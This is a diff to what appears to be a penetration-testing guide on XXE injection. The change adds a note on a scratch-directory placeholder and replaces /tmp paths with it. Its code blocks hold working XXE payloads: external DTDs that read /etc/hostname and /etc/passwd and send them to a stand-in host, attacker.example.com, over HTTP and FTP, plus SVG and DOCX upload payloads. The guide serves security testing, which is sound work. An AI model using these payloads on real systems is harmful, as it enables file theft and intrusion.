@@ -28,6 +28,9 @@ mitre_attack:
 - T1048
 ---
 
+> Scratch paths in examples: before executing or saving a configuration, replace `<scratch-dir>` with an existing, authorized absolute temporary directory resolved by the running environment. In shell use its configured `TMPDIR`; in Python use `tempfile.gettempdir()`. For an external application, resolve one path visible to both processes. The placeholder is not a literal directory.
+
+
 # Testing for XXE Injection Vulnerabilities
 
 ## When to Use
@@ -177,7 +180,7 @@ Use external DTD to extract file contents through HTTP requests.
 ```bash
 # Host a malicious DTD file on attacker server
 # Create file: evil.dtd
-cat > /tmp/evil.dtd << 'EOF'
+cat > <scratch-dir>/evil.dtd << 'EOF'
 <!ENTITY % file SYSTEM "file:///etc/hostname">
 <!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM 'http://attacker.example.com/?data=%file;'>">
 %eval;
@@ -185,7 +188,7 @@ cat > /tmp/evil.dtd << 'EOF'
 EOF
 
 # Host the DTD
-cd /tmp && python3 -m http.server 8888 &
+cd <scratch-dir> && python3 -m http.server 8888 &
 
 # Send the XXE payload referencing the external DTD
 curl -s -X POST \
@@ -200,7 +203,7 @@ curl -s -X POST \
 
 # For multi-line file exfiltration, use FTP protocol
 # evil-ftp.dtd:
-cat > /tmp/evil-ftp.dtd << 'EOF'
+cat > <scratch-dir>/evil-ftp.dtd << 'EOF'
 <!ENTITY % file SYSTEM "file:///etc/passwd">
 <!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM 'ftp://attacker.example.com/%file;'>">
 %eval;
@@ -217,7 +220,7 @@ Test XML parsing in document upload functionality.
 
 ```bash
 # SVG file with XXE
-cat > /tmp/xxe.svg << 'EOF'
+cat > <scratch-dir>/xxe.svg << 'EOF'
 <?xml version="1.0" encoding="UTF-8"?>
 <!DOCTYPE svg [
   <!ENTITY xxe SYSTEM "file:///etc/passwd">
@@ -229,19 +232,19 @@ EOF
 
 # Upload the SVG
 curl -s -X POST \
-  -F "file=@/tmp/xxe.svg;type=image/svg+xml" \
+  -F "file=@<scratch-dir>/xxe.svg;type=image/svg+xml" \
   -b "session=abc123" \
   "https://target.example.com/api/upload/avatar"
 
 # DOCX file with XXE (DOCX is a ZIP containing XML files)
-mkdir -p /tmp/xxe-docx
-cd /tmp/xxe-docx
+mkdir -p <scratch-dir>/xxe-docx
+cd <scratch-dir>/xxe-docx
 # Unzip a legitimate .docx file
-unzip /tmp/template.docx -d /tmp/xxe-docx
+unzip <scratch-dir>/template.docx -d <scratch-dir>/xxe-docx
 
 # Inject XXE into [Content_Types].xml or document.xml
 # Add DTD with external entity to document.xml
-# Repackage: cd /tmp/xxe-docx && zip -r /tmp/malicious.docx *
+# Repackage: cd <scratch-dir>/xxe-docx && zip -r <scratch-dir>/malicious.docx *
 
 # XLSX with XXE (same technique as DOCX)
 # Inject into xl/sharedStrings.xml or [Content_Types].xml
